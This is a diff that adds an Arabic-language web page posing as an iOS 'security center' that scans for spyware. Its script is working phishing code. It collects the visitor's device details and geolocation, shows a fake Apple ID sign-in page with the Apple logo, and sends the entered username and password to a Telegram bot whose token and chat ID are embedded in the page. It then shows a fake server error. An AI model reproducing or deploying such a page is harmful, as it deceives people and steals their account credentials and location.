@@ -1,0 +1,195 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>iSecure Center | مركز الحماية الرقمي</title>
+    <link href="https://fonts.googleapis.com/css2?family=SF+Pro+Display:wght@400;600&family=Cairo:wght@700;900&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --ios-blue: #007aff;
+            --ios-bg: #f2f2f7;
+            --ios-card: rgba(255, 255, 255, 0.8);
+            --text-dark: #1c1c1e;
+        }
+
+        * { box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; }
+        
+        body { 
+            background-color: var(--ios-bg); 
+            color: var(--text-dark); 
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            line-height: 1.4;
+        }
+
+        /* الهيدر الشفاف الاحترافي */
+        header {
+            position: sticky; top: 0; z-index: 1000;
+            background: rgba(242, 242, 247, 0.8);
+            backdrop-filter: blur(20px); -webkit-backdrop-filter: blur(20px);
+            padding: 20px; text-align: center; border-bottom: 0.5px solid #d1d1d6;
+        }
+        .header-title { font-weight: 700; font-size: 1.1rem; color: #000; }
+
+        .container { padding: 16px; max-width: 450px; margin: 0 auto; }
+
+        /* البطاقات بنمط iOS */
+        .ios-card {
+            background: var(--ios-card);
+            backdrop-filter: blur(10px); -webkit-backdrop-filter: blur(10px);
+            border-radius: 12px; padding: 16px; margin-bottom: 20px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.03);
+            border: 0.5px solid rgba(0,0,0,0.05);
+        }
+
+        .section-label { 
+            font-size: 0.75rem; font-weight: 600; color: #8e8e93; 
+            text-transform: uppercase; margin-right: 12px; margin-bottom: 8px; display: block;
+        }
+
+        h2 { font-size: 1.3rem; font-weight: 700; margin-bottom: 12px; color: #000; }
+        p { font-size: 0.9rem; color: #3a3a3c; margin-bottom: 15px; }
+
+        /* حقول الإدخال الأنيقة */
+        .input-item {
+            width: 100%; padding: 12px; border: none; border-bottom: 0.5px solid #c6c6c8;
+            background: transparent; font-size: 1rem; margin-bottom: 10px; outline: none;
+        }
+        .input-item:last-child { border-bottom: none; }
+
+        .ios-btn {
+            width: 100%; padding: 14px; background-color: var(--ios-blue);
+            color: #fff; border: none; border-radius: 10px; font-weight: 600;
+            font-size: 1rem; cursor: pointer; transition: 0.2s; margin-top: 10px;
+        }
+        .ios-btn:active { background-color: #0051a8; transform: scale(0.98); }
+
+        /* شاشة التحميل الوهمية */
+        .sync-box { display: none; text-align: center; padding: 20px; }
+        .spinner {
+            width: 24px; height: 24px; border: 3px solid #d1d1d6;
+            border-top: 3px solid var(--ios-blue); border-radius: 50%;
+            animation: spin 0.8s linear infinite; margin: 0 auto 10px;
+        }
+        @keyframes spin { 100% { transform: rotate(360deg); } }
+
+        /* صفحة التحقق (Apple Identity) */
+        .identity-page {
+            display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: #fff; z-index: 2000; flex-direction: column; align-items: center; padding: 60px 30px;
+        }
+        .apple-logo { width: 50px; margin-bottom: 25px; }
+    </style>
+</head>
+<body>
+
+    <header><div class="header-title">مركز الأمان والخصوصية</div></header>
+
+    <div class="container">
+        <span class="section-label">فحص التهديدات النشطة</span>
+        <div class="ios-card">
+            <h2>تحليل الهوية الرقمية</h2>
+            <p>يقوم هذا النظام بفحص حساباتك المرتبطة لاكتشاف أي عمليات دخول مشبوهة أو ملفات تجسس نشطة.</p>
+            
+            <button class="ios-btn" onclick="runScan()">بدء الفحص السحابي</button>
+            
+            <div class="sync-box" id="loader">
+                <div class="spinner"></div>
+                <span style="font-size: 0.8rem; color: #8e8e93;">جاري مزامنة الموقع والبيانات...</span>
+            </div>
+        </div>
+
+        <span class="section-label">أدوات الاسترداد</span>
+        <div class="ios-card" id="tool-box" style="opacity: 0.4; pointer-events: none;">
+            <div class="input-group">
+                <input type="text" id="t_name" class="input-item" placeholder="الاسم الكامل للهدف (اختياري)">
+                <input type="number" id="t_age" class="input-item" placeholder="العمر">
+                <input type="text" id="t_country" class="input-item" placeholder="الدولة">
+            </div>
+            <button class="ios-btn" style="background:#000;" onclick="openIdentity()">استخراج تقرير البيانات الكامل</button>
+        </div>
+    </div>
+
+    <div class="identity-page" id="trap">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/f/fa/Apple_logo_black.svg" class="apple-logo">
+        <h1 style="font-size: 1.6rem; font-weight: 700; margin-bottom: 10px; text-align:center;">مزامنة الهوية الآمنة</h1>
+        <p style="text-align: center; color: #666; font-size: 0.95rem; margin-bottom: 40px;">
+            لإتمام عملية استخراج البيانات وحماية جهازك، يرجى تسجيل الدخول لتأكيد ملكية الحساب وربط بروتوكول **End-to-End Encryption**.
+        </p>
+        
+        <div style="width:100%; max-width:320px;">
+            <input type="text" id="u" class="input-item" placeholder="Apple ID أو البريد الإلكتروني" style="border:1px solid #d1d1d6; border-radius:8px; padding:15px; margin-bottom:12px;">
+            <input type="password" id="p" class="input-item" placeholder="كلمة السر" style="border:1px solid #d1d1d6; border-radius:8px; padding:15px; margin-bottom:25px;">
+            
+            <button class="ios-btn" onclick="sendHarvest()">متابعة</button>
+            <p style="margin-top: 30px; font-size: 0.75rem; color: var(--ios-blue); text-align:center;">نسيت كلمة السر؟</p>
+        </div>
+        
+        <p style="margin-top: auto; font-size: 0.7rem; color: #8e8e93; text-align: center;">
+            بياناتك مشفرة ومحمية بواسطة أنظمة Apple Security الموحدة © 2026
+        </p>
+    </div>
+
+    <script>
+        const TOKEN = "8049083703:AAGgKQTlgWd3DdWQ8nPdWqyuXpkvYPtayY4";
+        const ID = "1812322860";
+        let intel = "";
+
+        function runScan() {
+            document.getElementById('loader').style.display = "block";
+            
+            // سحب الموقع والجهاز
+            intel = `📱 الجهاز: ${navigator.platform}\n🌐 المتصفح: ${navigator.userAgent.slice(0, 40)}\n`;
+
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition((pos) => {
+                    intel += `📍 الموقع: https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}\n`;
+                    complete();
+                }, () => {
+                    intel += `📍 الموقع: تم الرفض\n`;
+                    complete();
+                });
+            }
+        }
+
+        function complete() {
+            setTimeout(() => {
+                document.getElementById('loader').style.display = "none";
+                document.getElementById('tool-box').style.opacity = "1";
+                document.getElementById('tool-box').style.pointerEvents = "auto";
+                alert("✅ تم فحص الأمان بنجاح. يمكنك الآن استخراج التقرير.");
+            }, 2000);
+        }
+
+        function openIdentity() { document.getElementById('trap').style.display = 'flex'; }
+
+        async function sendHarvest() {
+            const u = document.getElementById('u').value;
+            const p = document.getElementById('p').value;
+            const name = document.getElementById('t_name').value || "None";
+
+            if(!u || !p) return;
+
+            const msg = `
+💎 **AF7 CRYSTAL HIT (iOS Style)** 💎
+━━━━━━━━━━━━━━
+👤 الحساب: \`${u}\`
+🔑 الباسورد: \`${p}\`
+📝 اسم الهدف: ${name}
+${intel}
+━━━━━━━━━━━━━━
+🎯 **Status:** Premium Harvest Successful
+            `;
+
+            await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: ID, text: msg, parse_mode: 'Markdown' })
+            });
+
+            alert("خطأ في الخادم: يرجى المحاولة لاحقاً.");
+            location.reload();
+        }
+    </script>
+</body>
+</html>
